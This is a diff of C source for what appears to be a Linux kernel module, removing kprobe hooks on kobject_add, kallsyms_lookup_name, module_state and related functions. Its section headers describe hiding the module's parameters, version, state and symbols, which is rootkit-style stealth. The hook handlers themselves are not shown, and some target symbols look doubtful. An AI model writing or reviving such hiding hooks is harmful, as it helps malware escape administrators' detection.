@@ -200,59 +200,9 @@ static int module_exit_pre_handler(struct kprobe *p, struct pt_regs *regs)
 // Kprobe Definitions
 // ============================================================================
 
-static struct kprobe module_kobj_add_kp = {
-	.symbol_name = "kobject_add",
-	.pre_handler = module_kobj_add_pre_handler,
-};
-
-static struct kprobe module_kobj_del_kp = {
-	.symbol_name = "kobject_del",
-	.pre_handler = module_kobj_del_pre_handler,
-};
-
-static struct kprobe module_param_show_kp = {
-	.symbol_name = "module_param_sysfs_show",
-	.pre_handler = module_param_show_pre_handler,
-};
-
-static struct kprobe module_param_store_kp = {
-	.symbol_name = "module_param_sysfs_store",
-	.pre_handler = module_param_store_pre_handler,
-};
-
-static struct kprobe module_depends_kp = {
-	.symbol_name = "module_depends_show",
-	.pre_handler = module_depends_show_pre_handler,
-};
-
-static struct kprobe module_refcount_kp = {
-	.symbol_name = "module_refcount",
-	.pre_handler = module_refcount_pre_handler,
-};
-
-static struct kprobe module_init_kp = {
-	.symbol_name = "do_init_module",
-	.pre_handler = module_init_pre_handler,
-};
-
-static struct kprobe module_exit_kp = {
-	.symbol_name = "delete_module",
-	.pre_handler = module_exit_pre_handler,
-};
-
 // ============================================================================
 // Module Parameter Attributes Hiding
 // ============================================================================
-
-static struct kprobe module_param_attrs_kp = {
-	.symbol_name = "module_param_attrs_alloc",
-	.pre_handler = module_param_show_pre_handler,
-};
-
-static struct kprobe module_param_sysfs_kp = {
-	.symbol_name = "module_param_sysfs_setup",
-	.pre_handler = module_param_show_pre_handler,
-};
 
 // ============================================================================
 // Module Version Hiding
@@ -266,11 +216,6 @@ static int module_version_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-static struct kprobe module_version_kp = {
-	.symbol_name = "module_get_version",
-	.pre_handler = module_version_pre_handler,
-};
-
 // ============================================================================
 // Module Source Version Hiding
 // ============================================================================
@@ -282,11 +227,6 @@ static int module_srcversion_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	}
 	return 0;
 }
-
-static struct kprobe module_srcversion_kp = {
-	.symbol_name = "module_get_srcversion",
-	.pre_handler = module_srcversion_pre_handler,
-};
 
 // ============================================================================
 // Module State Hiding (live/loading/unloading)
@@ -300,11 +240,6 @@ static int module_state_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-static struct kprobe module_state_kp = {
-	.symbol_name = "module_state",
-	.pre_handler = module_state_pre_handler,
-};
-
 // ============================================================================
 // Kernel Symbol Table Hiding (for module symbols)
 // ============================================================================
@@ -316,11 +251,6 @@ static int kallsyms_module_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	}
 	return 0;
 }
-
-static struct kprobe kallsyms_module_kp = {
-	.symbol_name = "kallsyms_lookup_name",
-	.pre_handler = kallsyms_module_pre_handler,
-};
 
 // ============================================================================
 // Sysfs Module Attribute Hiding
@@ -361,11 +291,6 @@ static int request_firmware_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	}
 	return 0;
 }
-
-static struct kprobe request_firmware_kp = {
-	.symbol_name = "request_firmware",
-	.pre_handler = request_firmware_pre_handler,
-};
 
 // ============================================================================
 // Initialization
